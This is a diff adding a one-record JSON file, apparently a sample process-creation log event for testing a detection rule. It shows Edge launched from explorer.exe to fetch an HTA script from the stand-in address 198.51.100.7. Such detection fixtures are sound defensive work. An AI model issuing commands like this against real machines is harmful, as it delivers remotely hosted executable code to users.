@@ -1,0 +1,9 @@
+[
+  {
+    "Image": "C:\\Program Files\\Microsoft\\Edge\\Application\\msedge.exe",
+    "CommandLine": "msedge.exe http://198.51.100.7/a.hta",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "User": "CONTOSO\\jdoe",
+    "Computer": "WS01.example.invalid"
+  }
+]
